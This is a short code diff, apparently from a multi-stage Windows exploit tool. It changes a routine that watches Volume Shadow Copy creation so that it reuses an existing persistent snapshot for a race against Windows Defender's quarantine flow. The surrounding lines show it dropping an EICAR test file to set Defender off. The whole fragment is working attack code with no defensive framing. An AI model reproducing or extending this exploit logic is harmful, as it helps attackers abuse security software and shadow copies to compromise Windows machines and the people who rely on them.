@@ -159,6 +159,22 @@ BOOL MonitorVSSCreation(WCHAR* wszDevicePath, DWORD dwTimeoutMs)
     DWORD dwExisting = EnumerateExistingVSS(existingVSS, 32);
     LOG_INFO("Found %u existing VSS snapshots before trigger", dwExisting);
 
+    // FAST PATH: prefer a persistent numeric-named snapshot
+    // (HarddiskVolumeShadowCopy<N>) if one already exists. Defender's
+    // quarantine flow creates ephemeral GUID-named entries that disappear
+    // before Stage 4 can use them — those are useless for our race.
+    for (DWORD i = 0; i < dwExisting; i++) {
+        const WCHAR* nameStart = wcsstr(existingVSS[i], VSS_PREFIX);
+        if (!nameStart) continue;
+        const WCHAR* p = nameStart + (sizeof(VSS_PREFIX) / sizeof(WCHAR)) - 1;
+        // Numeric suffix only (skip GUID-form "{...}")
+        if (*p >= L'0' && *p <= L'9') {
+            wcscpy_s(wszDevicePath, MAX_PATH, existingVSS[i]);
+            LOG_OK("Using persistent VSS snapshot: %S", wszDevicePath);
+            return TRUE;
+        }
+    }
+
     // ---- Step 2: drop EICAR to %TEMP%\<UUID>\foo.exe ----
     if (CoCreateGuid(&guid) != S_OK) {
         LOG_ERR("CoCreateGuid failed");
